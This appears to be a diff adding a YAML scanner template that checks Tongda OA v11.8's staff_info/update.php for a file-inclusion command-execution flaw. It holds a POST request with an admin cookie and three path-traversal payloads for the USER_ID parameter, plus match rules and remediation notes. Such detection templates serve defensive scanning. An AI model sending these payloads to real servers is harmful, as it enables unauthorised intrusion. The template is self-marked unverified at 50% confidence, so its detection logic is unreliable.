@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-20940'
+Name: '通达OA v11.8 update.php 后台文件包含命令执行漏洞（同结构参数变体合并 x3）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/general/hr/manage/staff_info/update.php?USER_ID=$payload'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=---------------------------17518323986548992951984057104
+      Cookie: USER_NAME_COOKIE=admin; OA_USER_ID=admin; PHPSESSID=kqfgar7u3c0ang0es41u3u67p4; SID_1=a63eb31
+    Payloads:
+      - '../../general/reportshop/workshop/report/attachment-remark/.user'
+      - '../../general/.user'
+      - '../../general/reportshop/workshop/report/attachment-remark/1.php'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [ERROR]
+      [INFO]
+      [WARN]
+      <?php
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /general/hr/manage/staff_info/update.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-0614-2.yaml | 通达OA v11.8 update.php 后台文件包含命令执行漏洞
+  - vuln-Tss-0775.yaml | 
+  - vuln-Tss-2907.yaml | 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  http://wiki.peiqi.tech
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA v11.8 update.php 后台文件包含命令执行漏洞（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /general/hr/manage/staff_info/update.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-0614-2.yaml | 通达OA v11.8 update.php 后台文件包含命令执行漏洞
+      - vuln-Tss-0775.yaml | 
+      - vuln-Tss-2907.yaml | 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
